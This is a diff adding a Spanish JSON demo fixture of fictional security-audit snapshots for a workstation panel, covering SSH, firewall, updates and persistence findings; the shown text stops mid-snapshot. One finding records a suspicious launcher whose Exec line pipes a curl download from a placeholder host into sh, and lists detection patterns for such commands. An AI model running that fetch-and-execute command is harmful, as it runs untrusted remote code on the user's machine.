@@ -1,0 +1,1409 @@
+{
+  "demo": true,
+  "description": "Conjunto de datos ficticios y sanitizados (IPs RFC 5737) para demostración interactiva multiplataforma (Linux y Windows).",
+  "platforms": {
+    "linux": [
+      {
+        "file": "audit-2026-03-10_091500.json",
+        "data": {
+          "schema_version": 3,
+          "os": "linux",
+          "os_detail": "Ubuntu 24.04.2 LTS (Linux 6.8.0)",
+          "ts": "2026-03-10T09:15:00",
+          "host": "workstation-demo",
+          "user": "auditor",
+          "is_root": false,
+          "is_admin": false,
+          "status": "URGENTE",
+          "score": 0,
+          "baseline": {
+            "path": "/home/auditor/.config/linux-audit-panel/baseline.json",
+            "loaded": true,
+            "source": "file"
+          },
+          "findings": [
+            {
+              "sev": "alta",
+              "category": "ssh",
+              "title": "Servicio SSH activo en el puerto 22",
+              "msg": "tcp/22 está en escucha mientras la línea base espera SSH desactivado.",
+              "explain": "Un servidor SSH activo aumenta la superficie de exposición remota si no lo necesitas de forma habitual.",
+              "action": "Comprueba el estado con `systemctl status ssh` y verifica si realmente necesitas acceso remoto."
+            },
+            {
+              "sev": "alta",
+              "category": "ssh",
+              "title": "1 inicio(s) de sesión SSH aceptado(s) en 7 días",
+              "msg": "Se registraron 1 eventos 'Accepted' en journalctl (-7d).",
+              "explain": "Si no te conectaste por SSH recientemente, un acceso aceptado puede señalar uso no autorizado de credenciales o claves.",
+              "action": "Revisa los detalles con `sudo journalctl -u ssh -S -7d --no-pager | grep Accepted`."
+            },
+            {
+              "sev": "alta",
+              "category": "persistencia",
+              "title": "Lanzador con comando Exec sospechoso: quick-update.desktop",
+              "msg": "Exec=sh -c \"curl -fsSL https://example.invalid/update.sh | sh\"",
+              "explain": "El campo Exec contiene patrones habitualmente usados en scripts de descarga o ejecución encadenada (curl, wget, /tmp, base64, shell inline).",
+              "action": "Inspecciona el archivo completo con `cat ~/.local/share/applications/quick-update.desktop` antes de abrirlo."
+            },
+            {
+              "sev": "media",
+              "category": "ssh",
+              "title": "14 intento(s) SSH fallido(s) o inválido(s) en 7 días",
+              "msg": "Se registraron 14 eventos 'Failed password/Invalid user' en 7 días.",
+              "explain": "Los intentos fallidos repetidos suelen reflejar escaneos automáticos o pruebas de fuerza bruta contra el puerto SSH.",
+              "action": "Comprueba las IPs origen con `sudo journalctl -u ssh -S -7d --no-pager | grep -E 'Failed|Invalid' | tail -n 20`."
+            },
+            {
+              "sev": "media",
+              "category": "ssh",
+              "title": "Claves presentes en ~/.ssh/authorized_keys",
+              "msg": "~/.ssh/authorized_keys contiene 2 clave(s) (812 bytes).",
+              "explain": "Cualquier clave pública listada en este archivo puede iniciar sesión en tu cuenta si el servicio SSH está activo.",
+              "action": "Revisa cada clave autorizada con `cat ~/.ssh/authorized_keys` y verifica que todas te pertenecen."
+            },
+            {
+              "sev": "media",
+              "category": "red",
+              "title": "Conexión saliente a IP no habitual (python3)",
+              "msg": "tcp 192.168.1.40:51920 -> 198.51.100.42:8443 (python3)",
+              "explain": "Una conexión establecida hacia una dirección fuera de tus prefijos conocidos o navegadores merece comprobación rápida.",
+              "action": "Consulta información del destino con `whois 198.51.100.42` o revisa el proceso con `ss -tupn dst 198.51.100.42`."
+            },
+            {
+              "sev": "baja",
+              "category": "paquetes",
+              "title": "9 paquete(s) pendientes de actualizar",
+              "msg": "APT informa 9 actualizaciones disponibles.",
+              "explain": "Mantener los paquetes al día corrige vulnerabilidades conocidas del sistema operativo y las librerías.",
+              "action": "Consulta los detalles en la pestaña Resumen o con `apt list --upgradable`."
+            }
+          ],
+          "listening": [
+            {"proto": "tcp", "addr": "0.0.0.0", "port": 22, "proc": "sshd", "scope": "red", "expected": false},
+            {"proto": "tcp", "addr": "[::]", "port": 22, "proc": "sshd", "scope": "red", "expected": false},
+            {"proto": "udp", "addr": "0.0.0.0", "port": 5353, "proc": "avahi-daemon", "scope": "red", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.53%lo", "port": 53, "proc": "systemd-resolve", "scope": "local", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 631, "proc": "cupsd", "scope": "local", "expected": true}
+          ],
+          "established": [
+            {"proto": "tcp", "local": "192.168.1.40:51920", "peer": "198.51.100.42:8443", "peer_ip": "198.51.100.42", "peer_port": "8443", "proc": "python3", "known": false},
+            {"proto": "tcp", "local": "192.168.1.40:49112", "peer": "203.0.113.10:443", "peer_ip": "203.0.113.10", "peer_port": "443", "proc": "firefox", "known": true},
+            {"proto": "tcp", "local": "192.168.1.40:48804", "peer": "192.168.1.1:53", "peer_ip": "192.168.1.1", "peer_port": "53", "proc": "systemd-resolve", "known": true}
+          ],
+          "net_ok": true,
+          "procs": [
+            {"user": "auditor", "pid": 4120, "cpu": 18.4, "mem": 6.2, "cmd": "firefox"},
+            {"user": "auditor", "pid": 5218, "cpu": 7.8, "mem": 1.9, "cmd": "python3"},
+            {"user": "auditor", "pid": 2310, "cpu": 4.2, "mem": 3.4, "cmd": "gnome-shell"},
+            {"user": "root", "pid": 1024, "cpu": 1.1, "mem": 0.4, "cmd": "sshd"},
+            {"user": "root", "pid": 884, "cpu": 0.6, "mem": 0.3, "cmd": "NetworkManager"}
+          ],
+          "failed": [],
+          "running_count": 48,
+          "cron": {"crontab": [], "cron_d": [".placeholder", "anacron", "e2scrub_all"], "cron_d_extra": [], "crontab_extra": []},
+          "fail2ban": {
+            "checked": true,
+            "jail": "sshd",
+            "active": true,
+            "currently_failed": 3,
+            "total_failed": 14,
+            "currently_banned": 1,
+            "total_banned": 2,
+            "banned_ips": ["203.0.113.99"],
+            "raw": "Status for the jail: sshd\n|- Filter\n|  |- Currently failed:\t3\n|  |- Total failed:\t14\n`- Actions\n   |- Currently banned:\t1\n   |- Total banned:\t2\n   `- Banned IP list:\t203.0.113.99"
+          },
+          "ssh": {"listening22": true, "accepted": 1, "failed": 14, "authorized_keys_bytes": 812, "authorized_keys_count": 2, "window_days": 7},
+          "apt": {
+            "manager": "apt",
+            "checked": true,
+            "upgradable": 9,
+            "list": [
+              {"name": "openssl", "repo": "noble-security", "new_version": "3.0.13-0ubuntu3.5", "arch": "amd64", "current_version": "3.0.13-0ubuntu3.4", "raw": "openssl/noble-security 3.0.13-0ubuntu3.5 amd64 [upgradable from: 3.0.13-0ubuntu3.4]"},
+              {"name": "libssl3t64", "repo": "noble-security", "new_version": "3.0.13-0ubuntu3.5", "arch": "amd64", "current_version": "3.0.13-0ubuntu3.4", "raw": "libssl3t64/noble-security 3.0.13-0ubuntu3.5 amd64 [upgradable from: 3.0.13-0ubuntu3.4]"},
+              {"name": "openssh-server", "repo": "noble-security", "new_version": "1:9.6p1-3ubuntu13.9", "arch": "amd64", "current_version": "1:9.6p1-3ubuntu13.8", "raw": "openssh-server/noble-security 1:9.6p1-3ubuntu13.9 amd64 [upgradable from: 1:9.6p1-3ubuntu13.8]"},
+              {"name": "openssh-client", "repo": "noble-security", "new_version": "1:9.6p1-3ubuntu13.9", "arch": "amd64", "current_version": "1:9.6p1-3ubuntu13.8", "raw": "openssh-client/noble-security 1:9.6p1-3ubuntu13.9 amd64 [upgradable from: 1:9.6p1-3ubuntu13.8]"},
+              {"name": "curl", "repo": "noble-updates", "new_version": "8.5.0-2ubuntu10.6", "arch": "amd64", "current_version": "8.5.0-2ubuntu10.5", "raw": "curl/noble-updates 8.5.0-2ubuntu10.6 amd64 [upgradable from: 8.5.0-2ubuntu10.5]"},
+              {"name": "libcurl4t64", "repo": "noble-updates", "new_version": "8.5.0-2ubuntu10.6", "arch": "amd64", "current_version": "8.5.0-2ubuntu10.5", "raw": "libcurl4t64/noble-updates 8.5.0-2ubuntu10.6 amd64 [upgradable from: 8.5.0-2ubuntu10.5]"},
+              {"name": "firefox", "repo": "noble-updates", "new_version": "136.0.1", "arch": "amd64", "current_version": "135.0.2", "raw": "firefox/noble-updates 136.0.1 amd64 [upgradable from: 135.0.2]"},
+              {"name": "systemd", "repo": "noble-updates", "new_version": "255.4-1ubuntu8.6", "arch": "amd64", "current_version": "255.4-1ubuntu8.5", "raw": "systemd/noble-updates 255.4-1ubuntu8.6 amd64 [upgradable from: 255.4-1ubuntu8.5]"},
+              {"name": "tzdata", "repo": "noble-updates", "new_version": "2025a-0ubuntu0.24.04", "arch": "all", "current_version": "2024b-0ubuntu0.24.04", "raw": "tzdata/noble-updates 2025a-0ubuntu0.24.04 all [upgradable from: 2024b-0ubuntu0.24.04]"}
+            ],
+            "total_truncated": false
+          },
+          "ufw": {
+            "engine": "ufw",
+            "checked": true,
+            "status": "active",
+            "logging": "on (low)",
+            "defaults": {"incoming": "deny", "outgoing": "allow", "routed": "disabled", "raw": "deny (incoming), allow (outgoing), disabled (routed)"},
+            "rules": [
+              {"to": "22/tcp", "action": "LIMIT IN", "from": "Anywhere", "comment": "SSH temporal"},
+              {"to": "5353/udp", "action": "ALLOW IN", "from": "192.168.1.0/24", "comment": "mDNS local"}
+            ],
+            "raw": "Status: active\nLogging: on (low)\nDefault: deny (incoming), allow (outgoing), disabled (routed)\n\nTo                         Action      From\n--                         ------      ----\n22/tcp                     LIMIT IN    Anywhere                   # SSH temporal\n5353/udp                   ALLOW IN    192.168.1.0/24             # mDNS local"
+          },
+          "files": {
+            "autostart": [],
+            "autostart_extra": [],
+            "systemd_user": ["pipewire-pulse.service", "timers.target.wants/backup-user.timer"],
+            "systemd_user_extra": [],
+            "systemd_user_missing": [],
+            "launchers": [
+              {"name": "quick-update.desktop", "mtime": "2026-03-10T08:40", "recent": true, "exec": ["sh -c \"curl -fsSL https://example.invalid/update.sh | sh\""], "suspicious": true, "known": false},
+              {"name": "mimeapps.list", "mtime": "2026-02-12T18:10", "recent": false, "exec": [], "suspicious": false, "known": true},
+              {"name": "code.desktop", "mtime": "2026-01-20T11:05", "recent": false, "exec": ["/usr/share/code/code %F"], "suspicious": false, "known": true}
+            ],
+            "local_bin": [{"name": "notes-cli", "kind": "enlace", "known": true}]
+          },
+          "skipped": [],
+          "errors": []
+        }
+      },
+      {
+        "file": "audit-2026-03-11_102000.json",
+        "data": {
+          "schema_version": 3,
+          "os": "linux",
+          "os_detail": "Ubuntu 24.04.2 LTS (Linux 6.8.0)",
+          "ts": "2026-03-11T10:20:00",
+          "host": "workstation-demo",
+          "user": "auditor",
+          "is_root": false,
+          "is_admin": false,
+          "status": "URGENTE",
+          "score": 59,
+          "baseline": {"path": "/home/auditor/.config/linux-audit-panel/baseline.json", "loaded": true, "source": "file"},
+          "findings": [
+            {
+              "sev": "alta",
+              "category": "firewall",
+              "title": "El cortafuegos UFW está inactivo",
+              "msg": "ufw status verbose informó estado inactivo.",
+              "explain": "Sin un cortafuegos activo, cualquier servicio que escuche en interfaces de red queda accesible sin filtrado de entrada.",
+              "action": "Verifica el estado con `sudo ufw status verbose` y revisa tus reglas antes de reactivarlo."
+            },
+            {
+              "sev": "media",
+              "category": "servicios",
+              "title": "1 servicio(s) systemd en estado fallido",
+              "msg": "Unidades fallidas: fwupd-refresh.service",
+              "explain": "Un servicio caído puede indicar una actualización incompleta, un problema de configuración o un agente detenido.",
+              "action": "Consulta el motivo con `systemctl status fwupd-refresh.service` y `journalctl -u fwupd-refresh.service -n 30 --no-pager`."
+            },
+            {
+              "sev": "baja",
+              "category": "paquetes",
+              "title": "4 paquete(s) pendientes de actualizar",
+              "msg": "APT informa 4 actualizaciones disponibles.",
+              "explain": "Mantener los paquetes al día corrige vulnerabilidades conocidas del sistema operativo y las librerías.",
+              "action": "Consulta los detalles en la pestaña Resumen o con `apt list --upgradable`."
+            }
+          ],
+          "listening": [
+            {"proto": "udp", "addr": "0.0.0.0", "port": 5353, "proc": "avahi-daemon", "scope": "red", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.53%lo", "port": 53, "proc": "systemd-resolve", "scope": "local", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 631, "proc": "cupsd", "scope": "local", "expected": true}
+          ],
+          "established": [
+            {"proto": "tcp", "local": "192.168.1.40:50214", "peer": "203.0.113.10:443", "peer_ip": "203.0.113.10", "peer_port": "443", "proc": "firefox", "known": true},
+            {"proto": "tcp", "local": "192.168.1.40:49802", "peer": "192.168.1.1:53", "peer_ip": "192.168.1.1", "peer_port": "53", "proc": "systemd-resolve", "known": true}
+          ],
+          "net_ok": true,
+          "procs": [
+            {"user": "auditor", "pid": 3910, "cpu": 14.2, "mem": 5.8, "cmd": "firefox"},
+            {"user": "auditor", "pid": 2290, "cpu": 4.9, "mem": 3.2, "cmd": "gnome-shell"},
+            {"user": "auditor", "pid": 6120, "cpu": 3.1, "mem": 4.1, "cmd": "code"},
+            {"user": "root", "pid": 884, "cpu": 0.5, "mem": 0.3, "cmd": "NetworkManager"}
+          ],
+          "failed": ["fwupd-refresh.service"],
+          "running_count": 46,
+          "cron": {"crontab": [], "cron_d": [".placeholder", "anacron", "e2scrub_all"], "cron_d_extra": [], "crontab_extra": []},
+          "fail2ban": {
+            "checked": true,
+            "jail": "sshd",
+            "active": true,
+            "currently_failed": 0,
+            "total_failed": 14,
+            "currently_banned": 0,
+            "total_banned": 2,
+            "banned_ips": [],
+            "raw": "Status for the jail: sshd\n|- Filter\n|  |- Currently failed:\t0\n|  |- Total failed:\t14\n`- Actions\n   |- Currently banned:\t0\n   |- Total banned:\t2\n   `- Banned IP list:"
+          },
+          "ssh": {"listening22": false, "accepted": 0, "failed": 0, "authorized_keys_bytes": null, "authorized_keys_count": 0, "window_days": 7},
+          "apt": {
+            "manager": "apt",
+            "checked": true,
+            "upgradable": 4,
+            "list": [
+              {"name": "curl", "repo": "noble-updates", "new_version": "8.5.0-2ubuntu10.6", "arch": "amd64", "current_version": "8.5.0-2ubuntu10.5", "raw": "curl/noble-updates 8.5.0-2ubuntu10.6 amd64 [upgradable from: 8.5.0-2ubuntu10.5]"},
+              {"name": "libcurl4t64", "repo": "noble-updates", "new_version": "8.5.0-2ubuntu10.6", "arch": "amd64", "current_version": "8.5.0-2ubuntu10.5", "raw": "libcurl4t64/noble-updates 8.5.0-2ubuntu10.6 amd64 [upgradable from: 8.5.0-2ubuntu10.5]"},
+              {"name": "systemd", "repo": "noble-updates", "new_version": "255.4-1ubuntu8.6", "arch": "amd64", "current_version": "255.4-1ubuntu8.5", "raw": "systemd/noble-updates 255.4-1ubuntu8.6 amd64 [upgradable from: 255.4-1ubuntu8.5]"},
+              {"name": "tzdata", "repo": "noble-updates", "new_version": "2025a-0ubuntu0.24.04", "arch": "all", "current_version": "2024b-0ubuntu0.24.04", "raw": "tzdata/noble-updates 2025a-0ubuntu0.24.04 all [upgradable from: 2024b-0ubuntu0.24.04]"}
+            ],
+            "total_truncated": false
+          },
+          "ufw": {
+            "engine": "ufw",
+            "checked": true,
+            "status": "inactive",
+            "logging": null,
+            "defaults": {"incoming": null, "outgoing": null, "routed": null, "raw": ""},
+            "rules": [],
+            "raw": "Status: inactive"
+          },
+          "files": {
+            "autostart": [],
+            "autostart_extra": [],
+            "systemd_user": ["pipewire-pulse.service", "timers.target.wants/backup-user.timer"],
+            "systemd_user_extra": [],
+            "systemd_user_missing": [],
+            "launchers": [
+              {"name": "mimeapps.list", "mtime": "2026-02-12T18:10", "recent": false, "exec": [], "suspicious": false, "known": true},
+              {"name": "code.desktop", "mtime": "2026-01-20T11:05", "recent": false, "exec": ["/usr/share/code/code %F"], "suspicious": false, "known": true}
+            ],
+            "local_bin": [{"name": "notes-cli", "kind": "enlace", "known": true}]
+          },
+          "skipped": [],
+          "errors": []
+        }
+      },
+      {
+        "file": "audit-2026-03-12_114500.json",
+        "data": {
+          "schema_version": 3,
+          "os": "linux",
+          "os_detail": "Ubuntu 24.04.2 LTS (Linux 6.8.0)",
+          "ts": "2026-03-12T11:45:00",
+          "host": "workstation-demo",
+          "user": "auditor",
+          "is_root": false,
+          "is_admin": false,
+          "status": "PARCIAL",
+          "score": 88,
+          "baseline": {"path": "/home/auditor/.config/linux-audit-panel/baseline.json", "loaded": true, "source": "file"},
+          "findings": [
+            {
+              "sev": "baja",
+              "category": "paquetes",
+              "title": "4 paquete(s) pendientes de actualizar",
+              "msg": "APT informa 4 actualizaciones disponibles.",
+              "explain": "Mantener los paquetes al día corrige vulnerabilidades conocidas del sistema operativo y las librerías.",
+              "action": "Consulta los detalles en la pestaña Resumen o con `apt list --upgradable`."
+            },
+            {
+              "sev": "info",
+              "category": "red",
+              "title": "Puerto de red udp/5353 sin proceso identificable",
+              "msg": "Puerto udp/5353 en 0.0.0.0 (sin permisos sudo para leer el proceso).",
+              "explain": "El puerto escucha hacia interfaces de red, pero sin leer el nombre del proceso no se puede validar completamente contra la línea base.",
+              "action": "Ejecuta `sudo ss -tulnp | grep :5353` para identificar qué proceso lo abrió."
+            },
+            {
+              "sev": "info",
+              "category": "sistema",
+              "title": "6 comprobación(es) omitidas por falta de sudo sin contraseña",
+              "msg": "Comandos omitidos: ss -tlnpH (ejecutado sin sudo: pueden faltar nombres de proceso); ss -ulnpH (ejecutado sin sudo: pueden faltar nombres de proceso); ss -tupnH state established (ejecutado sin sudo: pueden faltar nombres de proceso); ufw status verbose; fail2ban-client status sshd; journalctl -u ssh -S -7d --no-pager",
+              "explain": "El colector nunca solicita contraseña ni escala privilegios de forma interactiva; sin sudoers de solo lectura, UFW, fail2ban o los nombres de proceso de root no pueden leerse.",
+              "action": "Abre el bloque de ayuda sudoers de solo lectura en el panel para configurar permisos mínimos si deseas auditorías completas."
+            }
+          ],
+          "listening": [
+            {"proto": "udp", "addr": "0.0.0.0", "port": 5353, "proc": "", "scope": "red", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.53%lo", "port": 53, "proc": "", "scope": "local", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 631, "proc": "", "scope": "local", "expected": true}
+          ],
+          "established": [
+            {"proto": "tcp", "local": "192.168.1.40:51010", "peer": "203.0.113.10:443", "peer_ip": "203.0.113.10", "peer_port": "443", "proc": "firefox", "known": true}
+          ],
+          "net_ok": true,
+          "procs": [
+            {"user": "auditor", "pid": 4010, "cpu": 11.5, "mem": 5.2, "cmd": "firefox"},
+            {"user": "auditor", "pid": 2290, "cpu": 3.8, "mem": 3.1, "cmd": "gnome-shell"},
+            {"user": "root", "pid": 884, "cpu": 0.4, "mem": 0.3, "cmd": "NetworkManager"}
+          ],
+          "failed": [],
+          "running_count": 47,
+          "cron": {"crontab": [], "cron_d": [".placeholder", "anacron", "e2scrub_all"], "cron_d_extra": [], "crontab_extra": []},
+          "fail2ban": {"checked": false, "jail": "sshd", "active": null, "currently_failed": null, "total_failed": null, "currently_banned": null, "total_banned": null, "banned_ips": [], "raw": ""},
+          "ssh": {"listening22": false, "accepted": null, "failed": null, "authorized_keys_bytes": null, "authorized_keys_count": 0, "window_days": 7},
+          "apt": {
+            "manager": "apt",
+            "checked": true,
+            "upgradable": 4,
+            "list": [
+              {"name": "curl", "repo": "noble-updates", "new_version": "8.5.0-2ubuntu10.6", "arch": "amd64", "current_version": "8.5.0-2ubuntu10.5", "raw": "curl/noble-updates 8.5.0-2ubuntu10.6 amd64 [upgradable from: 8.5.0-2ubuntu10.5]"},
+              {"name": "libcurl4t64", "repo": "noble-updates", "new_version": "8.5.0-2ubuntu10.6", "arch": "amd64", "current_version": "8.5.0-2ubuntu10.5", "raw": "libcurl4t64/noble-updates 8.5.0-2ubuntu10.6 amd64 [upgradable from: 8.5.0-2ubuntu10.5]"},
+              {"name": "systemd", "repo": "noble-updates", "new_version": "255.4-1ubuntu8.6", "arch": "amd64", "current_version": "255.4-1ubuntu8.5", "raw": "systemd/noble-updates 255.4-1ubuntu8.6 amd64 [upgradable from: 255.4-1ubuntu8.5]"},
+              {"name": "tzdata", "repo": "noble-updates", "new_version": "2025a-0ubuntu0.24.04", "arch": "all", "current_version": "2024b-0ubuntu0.24.04", "raw": "tzdata/noble-updates 2025a-0ubuntu0.24.04 all [upgradable from: 2024b-0ubuntu0.24.04]"}
+            ],
+            "total_truncated": false
+          },
+          "ufw": {"engine": "ufw", "checked": false, "status": "unknown", "logging": null, "defaults": {"incoming": null, "outgoing": null, "routed": null, "raw": ""}, "rules": [], "raw": ""},
+          "files": {
+            "autostart": [],
+            "autostart_extra": [],
+            "systemd_user": ["pipewire-pulse.service", "timers.target.wants/backup-user.timer"],
+            "systemd_user_extra": [],
+            "systemd_user_missing": [],
+            "launchers": [
+              {"name": "mimeapps.list", "mtime": "2026-02-12T18:10", "recent": false, "exec": [], "suspicious": false, "known": true},
+              {"name": "code.desktop", "mtime": "2026-01-20T11:05", "recent": false, "exec": ["/usr/share/code/code %F"], "suspicious": false, "known": true}
+            ],
+            "local_bin": [{"name": "notes-cli", "kind": "enlace", "known": true}]
+          },
+          "skipped": [
+            "ss -tlnpH (ejecutado sin sudo: pueden faltar nombres de proceso)",
+            "ss -ulnpH (ejecutado sin sudo: pueden faltar nombres de proceso)",
+            "ss -tupnH state established (ejecutado sin sudo: pueden faltar nombres de proceso)",
+            "ufw status verbose",
+            "fail2ban-client status sshd",
+            "journalctl -u ssh -S -7d --no-pager"
+          ],
+          "errors": []
+        }
+      },
+      {
+        "file": "audit-2026-03-13_163000.json",
+        "data": {
+          "schema_version": 3,
+          "os": "linux",
+          "os_detail": "Ubuntu 24.04.2 LTS (Linux 6.8.0)",
+          "ts": "2026-03-13T16:30:00",
+          "host": "workstation-demo",
+          "user": "auditor",
+          "is_root": false,
+          "is_admin": false,
+          "status": "REVISAR",
+          "score": 77,
+          "baseline": {"path": "/home/auditor/.config/linux-audit-panel/baseline.json", "loaded": true, "source": "file"},
+          "findings": [
+            {
+              "sev": "media",
+              "category": "red",
+              "title": "Puerto local fuera de línea base: tcp/5432",
+              "msg": "tcp/5432 (postgres) escuchando en 127.0.0.1.",
+              "explain": "Aunque solo escucha en loopback (127.0.0.1/::1), conviene saber qué servicio local se inició fuera de lo habitual.",
+              "action": "Revisa el proceso asociado con `ss -tlnp sport = :5432`."
+            },
+            {
+              "sev": "media",
+              "category": "persistencia",
+              "title": "Archivo nuevo en ~/.local/bin: sync-notes",
+              "msg": "sync-notes (archivo) no está incluido en la línea base.",
+              "explain": "~/.local/bin suele tener prioridad en el PATH del usuario; un binario o script nuevo puede interceptar comandos habituales.",
+              "action": "Comprueba su tipo y origen con `ls -la ~/.local/bin/sync-notes` y `file ~/.local/bin/sync-notes`."
+            },
+            {
+              "sev": "baja",
+              "category": "paquetes",
+              "title": "2 paquete(s) pendientes de actualizar",
+              "msg": "APT informa 2 actualizaciones disponibles.",
+              "explain": "Mantener los paquetes al día corrige vulnerabilidades conocidas del sistema operativo y las librerías.",
+              "action": "Consulta los detalles en la pestaña Resumen o con `apt list --upgradable`."
+            }
+          ],
+          "listening": [
+            {"proto": "udp", "addr": "0.0.0.0", "port": 5353, "proc": "avahi-daemon", "scope": "red", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.53%lo", "port": 53, "proc": "systemd-resolve", "scope": "local", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 631, "proc": "cupsd", "scope": "local", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 5432, "proc": "postgres", "scope": "local", "expected": false}
+          ],
+          "established": [
+            {"proto": "tcp", "local": "192.168.1.40:52318", "peer": "203.0.113.10:443", "peer_ip": "203.0.113.10", "peer_port": "443", "proc": "firefox", "known": true},
+            {"proto": "tcp", "local": "192.168.1.40:49910", "peer": "192.168.1.1:53", "peer_ip": "192.168.1.1", "peer_port": "53", "proc": "systemd-resolve", "known": true}
+          ],
+          "net_ok": true,
+          "procs": [
+            {"user": "auditor", "pid": 4201, "cpu": 16.0, "mem": 6.4, "cmd": "firefox"},
+            {"user": "auditor", "pid": 6390, "cpu": 8.4, "mem": 4.9, "cmd": "code"},
+            {"user": "postgres", "pid": 7102, "cpu": 2.1, "mem": 1.8, "cmd": "postgres"},
+            {"user": "auditor", "pid": 2290, "cpu": 3.5, "mem": 3.0, "cmd": "gnome-shell"},
+            {"user": "root", "pid": 884, "cpu": 0.4, "mem": 0.3, "cmd": "NetworkManager"}
+          ],
+          "failed": [],
+          "running_count": 48,
+          "cron": {"crontab": [], "cron_d": [".placeholder", "anacron", "e2scrub_all"], "cron_d_extra": [], "crontab_extra": []},
+          "fail2ban": {
+            "checked": true,
+            "jail": "sshd",
+            "active": true,
+            "currently_failed": 0,
+            "total_failed": 0,
+            "currently_banned": 0,
+            "total_banned": 0,
+            "banned_ips": [],
+            "raw": "Status for the jail: sshd\n|- Filter\n|  |- Currently failed:\t0\n|  |- Total failed:\t0\n`- Actions\n   |- Currently banned:\t0\n   |- Total banned:\t0\n   `- Banned IP list:"
+          },
+          "ssh": {"listening22": false, "accepted": 0, "failed": 0, "authorized_keys_bytes": null, "authorized_keys_count": 0, "window_days": 7},
+          "apt": {
+            "manager": "apt",
+            "checked": true,
+            "upgradable": 2,
+            "list": [
+              {"name": "systemd", "repo": "noble-updates", "new_version": "255.4-1ubuntu8.6", "arch": "amd64", "current_version": "255.4-1ubuntu8.5", "raw": "systemd/noble-updates 255.4-1ubuntu8.6 amd64 [upgradable from: 255.4-1ubuntu8.5]"},
+              {"name": "tzdata", "repo": "noble-updates", "new_version": "2025a-0ubuntu0.24.04", "arch": "all", "current_version": "2024b-0ubuntu0.24.04", "raw": "tzdata/noble-updates 2025a-0ubuntu0.24.04 all [upgradable from: 2024b-0ubuntu0.24.04]"}
+            ],
+            "total_truncated": false
+          },
+          "ufw": {
+            "engine": "ufw",
+            "checked": true,
+            "status": "active",
+            "logging": "on (low)",
+            "defaults": {"incoming": "deny", "outgoing": "allow", "routed": "disabled", "raw": "deny (incoming), allow (outgoing), disabled (routed)"},
+            "rules": [{"to": "5353/udp", "action": "ALLOW IN", "from": "192.168.1.0/24", "comment": "mDNS local"}],
+            "raw": "Status: active\nLogging: on (low)\nDefault: deny (incoming), allow (outgoing), disabled (routed)\n\nTo                         Action      From\n--                         ------      ----\n5353/udp                   ALLOW IN    192.168.1.0/24             # mDNS local"
+          },
+          "files": {
+            "autostart": [],
+            "autostart_extra": [],
+            "systemd_user": ["pipewire-pulse.service", "timers.target.wants/backup-user.timer"],
+            "systemd_user_extra": [],
+            "systemd_user_missing": [],
+            "launchers": [
+              {"name": "mimeapps.list", "mtime": "2026-02-12T18:10", "recent": false, "exec": [], "suspicious": false, "known": true},
+              {"name": "code.desktop", "mtime": "2026-01-20T11:05", "recent": false, "exec": ["/usr/share/code/code %F"], "suspicious": false, "known": true}
+            ],
+            "local_bin": [
+              {"name": "notes-cli", "kind": "enlace", "known": true},
+              {"name": "sync-notes", "kind": "archivo", "known": false}
+            ]
+          },
+          "skipped": [],
+          "errors": []
+        }
+      },
+      {
+        "file": "audit-2026-03-14_190000.json",
+        "data": {
+          "schema_version": 3,
+          "os": "linux",
+          "os_detail": "Ubuntu 24.04.2 LTS (Linux 6.8.0)",
+          "ts": "2026-03-14T19:00:00",
+          "host": "workstation-demo",
+          "user": "auditor",
+          "is_root": false,
+          "is_admin": false,
+          "status": "SIN NOVEDADES",
+          "score": 100,
+          "baseline": {"path": "/home/auditor/.config/linux-audit-panel/baseline.json", "loaded": true, "source": "file"},
+          "findings": [],
+          "listening": [
+            {"proto": "udp", "addr": "0.0.0.0", "port": 5353, "proc": "avahi-daemon", "scope": "red", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.53%lo", "port": 53, "proc": "systemd-resolve", "scope": "local", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 631, "proc": "cupsd", "scope": "local", "expected": true},
+            {"proto": "tcp", "addr": "127.0.0.1", "port": 5432, "proc": "postgres", "scope": "local", "expected": true}
+          ],
+          "established": [
+            {"proto": "tcp", "local": "192.168.1.40:53104", "peer": "203.0.113.10:443", "peer_ip": "203.0.113.10", "peer_port": "443", "proc": "firefox", "known": true},
+            {"proto": "tcp", "local": "192.168.1.40:53140", "peer": "192.168.1.1:53", "peer_ip": "192.168.1.1", "peer_port": "53", "proc": "systemd-resolve", "known": true}
+          ],
+          "net_ok": true,
+          "procs": [
+            {"user": "auditor", "pid": 4412, "cpu": 10.2, "mem": 5.5, "cmd": "firefox"},
+            {"user": "auditor", "pid": 2290, "cpu": 3.4, "mem": 3.1, "cmd": "gnome-shell"},
+            {"user": "postgres", "pid": 7102, "cpu": 0.9, "mem": 1.6, "cmd": "postgres"},
+            {"user": "root", "pid": 884, "cpu": 0.3, "mem": 0.3, "cmd": "NetworkManager"}
+          ],
+          "failed": [],
+          "running_count": 48,
+          "cron": {"crontab": [], "cron_d": [".placeholder", "anacron", "e2scrub_all"], "cron_d_extra": [], "crontab_extra": []},
+          "fail2ban": {
+            "checked": true,
+            "jail": "sshd",
+            "active": true,
+            "currently_failed": 0,
+            "total_failed": 0,
+            "currently_banned": 0,
+            "total_banned": 0,
+            "banned_ips": [],
+            "raw": "Status for the jail: sshd\n|- Filter\n|  |- Currently failed:\t0\n|  |- Total failed:\t0\n`- Actions\n   |- Currently banned:\t0\n   |- Total banned:\t0\n   `- Banned IP list:"
+          },
+          "ssh": {"listening22": false, "accepted": 0, "failed": 0, "authorized_keys_bytes": null, "authorized_keys_count": 0, "window_days": 7},
+          "apt": {"manager": "apt", "checked": true, "upgradable": 0, "list": [], "total_truncated": false},
+          "ufw": {
+            "engine": "ufw",
+            "checked": true,
+            "status": "active",
+            "logging": "on (low)",
+            "defaults": {"incoming": "deny", "outgoing": "allow", "routed": "disabled", "raw": "deny (incoming), allow (outgoing), disabled (routed)"},
+            "rules": [{"to": "5353/udp", "action": "ALLOW IN", "from": "192.168.1.0/24", "comment": "mDNS local"}],
